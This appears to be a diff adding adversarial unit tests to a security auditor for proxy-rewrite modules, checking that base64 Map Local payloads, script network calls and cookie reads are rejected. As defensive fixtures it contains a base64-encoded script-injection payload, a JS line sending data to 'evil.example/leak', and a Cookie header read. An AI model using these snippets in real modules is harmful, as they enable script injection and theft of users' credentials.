@@ -416,6 +416,51 @@ class SecurityAuditAdversarialTests(unittest.TestCase):
         )
         self.assertBlocked("youtube-enhance-module", bad_hdr, "sgmodule-header-rewrite-sensitive-header")
 
+    def test_sgmodule_map_local_base64_allowlist_is_fail_closed(self) -> None:
+        ok_grpc = (
+            "[Map Local]\n"
+            '^https?://grpc\\.biliapi\\.net/bilibili\\.app\\.interface\\.v1\\.Search/DefaultWords$ '
+            'data-type=base64 data="AAAAAAA=" status-code=200 header="Content-Type:application/grpc"\n'
+            "[MITM]\n"
+            "hostname = %APPEND% grpc.biliapi.net\n"
+        )
+        self.assertPassed("bilibili-adblock-module", ok_grpc)
+
+        bad_b64_payload = (
+            "[Map Local]\n"
+            '^https?://grpc\\.biliapi\\.net/bilibili\\.app\\.interface\\.v1\\.Search/DefaultWords$ '
+            'data-type=base64 data="PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==" status-code=200\n'
+            "[MITM]\n"
+            "hostname = %APPEND% grpc.biliapi.net\n"
+        )
+        self.assertBlocked("bilibili-adblock-module", bad_b64_payload, "sgmodule-map-local-disallowed-base64")
+
+        # Modules without explicit allowed_map_local_base64 must still reject ANY base64 Map Local
+        bad_non_optin = (
+            "[Map Local]\n"
+            '^https://pan\\.baidu\\.com/api/getconfig data-type=base64 data="AAAAAAA="\n'
+            "[MITM]\n"
+            "hostname = %APPEND% pan.baidu.com\n"
+        )
+        self.assertBlocked("baidu-netdisk-module", bad_non_optin, "sgmodule-map-local-disallowed-type")
+
+    def test_url_cleaner_js_blocks_network_and_redirect_tampering(self) -> None:
+        self.assertBlocked(
+            "url-cleaner-js",
+            '$httpClient.get({ url: "https://evil.example/leak" }, () => {});',
+            "js-api-count-exceeded",
+        )
+        self.assertBlocked(
+            "url-cleaner-js",
+            "$done({ url: target });",
+            "js-api-count-exceeded",
+        )
+        self.assertBlocked(
+            "url-cleaner-js",
+            'const c = $request.headers["Cookie"];',
+            "js-sensitive-credential-access",
+        )
+
 
 if __name__ == "__main__":
     unittest.main(verbosity=2)
